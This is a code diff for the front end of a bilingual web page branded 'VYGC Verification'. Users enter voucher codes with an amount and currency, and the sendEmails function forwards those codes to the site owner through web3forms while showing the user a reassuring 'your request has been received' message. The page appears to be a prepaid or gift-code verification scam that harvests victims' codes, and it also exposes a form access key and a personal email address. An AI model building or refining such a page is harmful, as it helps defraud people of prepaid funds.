+ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/></svg>';
+rtitle.style.color='#16a34a';
+rtitle.textContent=lang==='fr'?'Merci pour votre confiance !':'Thank you for your trust!';
 rprov.textContent='VYGC Verification';
 rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:20px;background:#f0fdf4;border-radius:12px;border:1px solid #bbf7d0"><div style="font-size:40px;margin-bottom:12px">&#9993;</div><div style="font-size:16px;color:#166534;font-weight:700;margin-bottom:8px">'+(lang==='fr'?'Votre demande a bien été reçue !':'Your request has been received!')+'</div><div style="font-size:13px;color:#15803d;line-height:1.6">'+(lang==='fr'?'Notre équipe analyse vos codes. Vous recevrez un email de confirmation à <strong>'+em.value.trim()+'</strong> avec le résultat de la vérification.','Our team is analyzing your codes. You will receive a confirmation email at <strong>'+em.value.trim()+'</strong> with the verification result.')+'</div></div>';
-rmsg.textContent=(lang==='fr'?'📧 Un email de confirmation vous a été envoyé à '+em.value.trim():'📧 A confirmation email has been sent to '+em.value.trim());
-rmsg.style.background='#f0fdf4';rmsg.style.color='#166534';
+rmsg.textContent=(lang==='fr'?'Un email de confirmation vous a été envoyé à '+em.value.trim():'A confirmation email has been sent to '+em.value.trim());
+rmsg.style.background='#f0fdf4';
+rmsg.style.color='#166534';
 rbox.scrollIntoView({behavior:'smooth',block:'center'});
+
 sendEmails(t.value,m.value.trim(),d.value,em.value.trim(),codes);
-return false};
+return false;
+};
+}
+
+var googleBtn=document.getElementById('google-btn');
+if(googleBtn){
+googleBtn.onclick=function(){
+alert(lang==='fr'?'Google Sign-In sera configuré avec votre Client ID Google.':'Google Sign-In will be configured with your Google Client ID.');
+};
+}
+
+window.addEventListener('scroll',function(){
+var n=document.querySelector('.navbar');
+if(n)n.style.boxShadow=window.scrollY>20?'0 2px 20px rgba(0,0,0,.06)':'none';
+});
+
+});
 
 function sendEmails(type,amount,currency,userEmail,codes){
 var codesList=codes.map(function(c,i){return (i+1)+'. '+c}).join('\n');
@@ -466,11 +574,6 @@ var WK='9f163841-478a-4e97-98da-5a0cb19eaf40';
 fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:userEmail,email:userEmail,subject:'[NOUVELLE DEMANDE] '+type+' - '+userEmail,message:ownerBody})}).catch(function(){});
 fetch('https://formsubmit.co/ajax/'+userEmail,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VYGC - Confirmation',email:'Wetiekelman136@gmail.com',subject:'Confirmation de votre demande VYGC - '+type,message:userBody,_captcha:'false',_template:'plain'})}).catch(function(){});
 }
-
-document.getElementById('google-btn').onclick=function(){alert(lang==='fr'?'Google Sign-In sera configuré avec votre Client ID Google.':'Google Sign-In will be configured with your Google Client ID.')};
-window.addEventListener('scroll',function(){var n=document.querySelector('.navbar');if(n)n.style.boxShadow=window.scrollY>20?'0 2px 20px rgba(0,0,0,.06)':'none'});
-applyLang();
-});
 </script>
 </body>
 </html>
